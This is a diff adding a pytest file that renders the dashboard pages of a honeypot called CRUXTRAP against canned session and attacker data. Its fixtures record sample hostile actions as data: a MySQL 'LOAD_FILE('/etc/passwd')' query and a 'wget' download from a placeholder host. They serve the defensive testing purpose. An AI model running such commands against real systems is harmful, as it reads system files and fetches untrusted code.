@@ -1,0 +1,99 @@
+"""Render every dashboard page against canned rows (no database needed)."""
+
+from datetime import datetime, timedelta, timezone
+
+import pytest
+from fastapi.testclient import TestClient
+
+from api import main
+
+NOW = datetime.now(timezone.utc)
+SESSION = {
+    "id": "6907f590-c3cb-535d-ada3-dc3df9cfb1d2", "src_ip": "203.0.113.7", "username": "root",
+    "protocol": "mysql", "country": "Brazil", "city": "São Paulo", "commands_count": 3,
+    "malicious_count": 1, "login_attempts": 1, "login_success": True, "start_time": NOW,
+    "end_time": NOW, "duration_seconds": 75,
+}
+ATTACKER = {"src_ip": "203.0.113.7", "username": "root", "country": "Brazil", "city": None,
+            "protocols": ["mysql", "ssh"], "total_connections": 4, "total_commands": 9,
+            "first_seen": NOW, "last_seen": NOW, "is_tor": False, "is_scanner": False, "malicious": 1}
+ACTIONS = [
+    {"action_seq": 1, "action_type": "connection", "command": "", "is_malicious": False, "details": {},
+     "timestamp": NOW, "rl_action": "", "rl_pattern": "", "username": "", "password": ""},
+    {"action_seq": 2, "action_type": "authentication", "command": "MySQL login root", "is_malicious": False,
+     "details": {"auth_hash": "$mysqlna$aa*bb", "client_attributes": {"_client_name": "pymysql"}},
+     "timestamp": NOW, "rl_action": "", "rl_pattern": "", "username": "root", "password": ""},
+    {"action_seq": 3, "action_type": "query", "command": "SELECT LOAD_FILE('/etc/passwd')", "is_malicious": True,
+     "details": {}, "timestamp": NOW, "rl_action": "", "rl_pattern": "file_read", "username": "root", "password": ""},
+    {"action_seq": 4, "action_type": "command", "command": "wget http://x/y", "is_malicious": True, "details": {},
+     "timestamp": NOW, "rl_action": "FAKE", "rl_pattern": "download", "username": "root", "password": ""},
+    {"action_seq": 5, "action_type": "mail_captured", "command": "MAIL FROM", "is_malicious": True,
+     "details": {"mail_from": "a@b.example", "rcpt_count": 2, "subject": "Hi", "urls": ["http://x"], "size": 10},
+     "timestamp": NOW, "rl_action": "", "rl_pattern": "", "username": "", "password": ""},
+    {"action_seq": 6, "action_type": "disconnection", "command": "", "is_malicious": False,
+     "details": {"duration": 75, "reason": "client closed"}, "timestamp": NOW,
+     "rl_action": "", "rl_pattern": "", "username": "", "password": ""},
+]
+GENERIC = {**SESSION, **ATTACKER, "session_id": SESSION["id"], "action_type": "query", "command": "SELECT 1",
+           "rl_action": "ALLOW", "rl_pattern": "none", "is_malicious": True, "created_at": NOW, "c": 3,
+           "value": "root", "password": "admin", "attempts": 2, "sources": 1, "accepted": True,
+           "details": {"filename": "bot.sh", "size": 12, "mail_from": "a@b", "rcpt_to": ["x@y"], "subject": "s"}}
+
+
+async def fake_rows(query, *args):
+    if "generate_series" in query:
+        return [{"hour": NOW - timedelta(hours=23 - i), "sessions": i % 4, "hostile": i % 2} for i in range(24)]
+    if "FROM session_actions WHERE session_id" in query:
+        return ACTIONS
+    if "GROUP BY protocol" in query or "GROUP BY s.protocol" in query and "rl_action" not in query:
+        return [{"protocol": "ssh", "c": 5, "sessions": 5, "attackers": 2, "commands": 9, "logins": 4,
+                 "malicious": 2, "last_seen": NOW}]
+    if "s.protocol, a.rl_action" in query:
+        return [{"protocol": "ssh", "rl_action": "FAKE", "c": 3}, {"protocol": "ssh", "rl_action": "BLOCK", "c": 1}]
+    if "country" in query and "GROUP BY 1" in query:
+        return [{"country": "Brazil", "attackers": 3}]
+    return [GENERIC]
+
+
+async def fake_row(query, *args):
+    if "FROM sessions WHERE id" in query:
+        return SESSION if args[0] == SESSION["id"] else None
+    if "FROM attackers WHERE src_ip" in query:
+        return ATTACKER if args[0] == ATTACKER["src_ip"] else None
+    return {"attackers": 3, "attackers_24h": 1, "sessions": 5, "sessions_24h": 2, "commands": 9,
+            "commands_24h": 4, "malicious": 2, "hostile_sessions": 1}
+
+
+@pytest.fixture
+def client(monkeypatch):
+    monkeypatch.setattr(main, "fetch_rows", fake_rows)
+    monkeypatch.setattr(main, "fetch_row", fake_row)
+    return TestClient(main.app)
+
+
+@pytest.mark.parametrize("path", [
+    "/", "/sessions", "/sessions?protocol=ssh", "/sessions?protocol=bogus", f"/sessions/{SESSION['id']}",
+    "/attackers", "/attackers/203.0.113.7", "/credentials", "/credentials?protocol=mysql", "/captures", "/rl",
+])
+def test_pages_render(client, path):
+    r = client.get(path)
+    assert r.status_code == 200, r.text[:500]
+    assert "CRUXTRAP" in r.text and "Traceback" not in r.text
+
+
+def test_session_timeline_content(client):
+    html = client.get(f"/sessions/{SESSION['id']}").text
+    assert "$mysqlna$aa*bb" in html and "file read" in html and "rl-FAKE" in html
+    assert "Email captured" in html and "1m 15s" in html
+
+
+def test_not_found_pages(client):
+    for path in ("/sessions/nope", "/attackers/198.51.100.1", "/does-not-exist"):
+        r = client.get(path)
+        assert r.status_code == 404 and "Back to overview" in r.text
+    assert client.get("/api/nope").json() == {"detail": "Not Found"}
+
+
+def test_filters():
+    assert main._duration(5) == "5s" and main._duration(75) == "1m 15s" and main._duration(3725) == "1h 02m"
+    assert main._num(1234567) == "1,234,567" and main._num(None) == "0"
